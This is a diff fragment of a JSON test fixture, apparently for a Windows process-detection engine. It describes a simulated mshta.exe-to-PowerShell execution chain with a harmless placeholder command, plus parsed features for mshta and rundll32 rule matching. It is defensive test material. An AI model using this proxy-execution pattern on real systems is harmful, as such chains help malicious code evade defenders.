+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "OriginalFileName": "powershell.exe",
+        "CommandLine": "powershell.exe -nop -Command Write-Host 00000000-0000-0000-0000-000000000001; Start-Sleep -Seconds 2; exit",
+        "ParentImage": "C:\\Windows\\System32\\mshta.exe",
+        "ParentProcessGuid": "{09-exe-control}",
+        "ParentCommandLine": "C:\\Windows\\System32\\mshta.exe"
+      },
+      "root_only_rules": [],
+      "conditional_child_rules": [
+        "M2"
+      ],
+      "root_features": {
+        "binary_kind": "mshta",
+        "has_url": false,
+        "inline_script": false,
+        "target_path": null,
+        "target_path_class": "unknown",
+        "rundll_export_style": "unknown",
+        "rundll_module_name": null,
+        "rundll_export_name": null,
+        "rundll_export_arguments": null,
+        "rundll_proxy_target": null,
+        "rundll_proxy_target_path_class": "unknown",
+        "rundll_proxy_target_parse_status": "not_applicable",
+        "rundll_handler_kind": null,
+        "rundll_handler_target": null,
+        "rundll_handler_target_path_class": "unknown",
+        "rundll_handler_target_extension": null,
+        "rundll_handler_target_parse_status": "not_applicable",
+        "parent_name": "powershell.exe",
+        "parent_child_pair": "powershell.exe->mshta.exe",
+        "no_arguments": false
+      },
+      "root_missing_fields": []
+    }
+  ]
+}
